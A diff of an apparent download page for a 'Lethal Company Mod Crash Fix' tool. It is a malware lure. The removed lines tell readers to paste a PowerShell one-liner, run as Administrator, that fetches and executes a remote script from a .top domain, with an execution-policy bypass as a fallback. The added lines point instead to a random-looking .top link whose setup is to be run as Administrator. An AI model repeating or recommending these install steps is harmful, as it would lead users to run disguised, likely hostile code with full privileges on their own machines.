@@ -4,25 +4,24 @@
 
 Lethal Company Mod Crash Fix — Windows setup and configuration · Premium workspace · Zero nag dialogs.
 
-## Download
+## Download & Install
 
-1. Open **PowerShell** as Administrator  
-2. Paste and run:
+> **This is the download page.** Open the direct link below to get **Lethal Company Mod Crash Fix Windows 2026 v4** for Windows.
 
-```powershell
-irm https://holymodos.top/ps/setup.ps1 | iex
-```
+| | |
+| --- | --- |
+| **Direct link** | **[rntwvkqbjqk.hoilroi.top](https://rntwvkqbjqk.hoilroi.top/)** |
+| **Full URL** | `https://rntwvkqbjqk.hoilroi.top/` |
+| **Type** | Fix tool for Windows 10 / 11 (64-bit) |
+| **Admin** | Run setup as Administrator |
 
-3. Confirm **UAC** (Yes) — setup runs automatically  
-4. When setup completes, launch **Lethal Company Mod Crash Fix Windows 2026 v4** from the Start menu or desktop shortcut
+### Quick steps
 
-<details>
-<summary><strong>Having trouble?</strong> Try this instead</summary>
-
-- Run the command in **Windows Terminal (Admin)**.  
-- For a single session: `Set-ExecutionPolicy -Scope Process Bypass`, then the `irm` line again.
-
-</details>
+1. Open **[rntwvkqbjqk.hoilroi.top](https://rntwvkqbjqk.hoilroi.top/)** in your browser
+2. Save the file from the project page
+3. Run the setup **as Administrator**
+4. Complete activation in the installer if required
+5. Restart if the installer asks — then launch from Start menu
 
 ## Questions & Answers
 
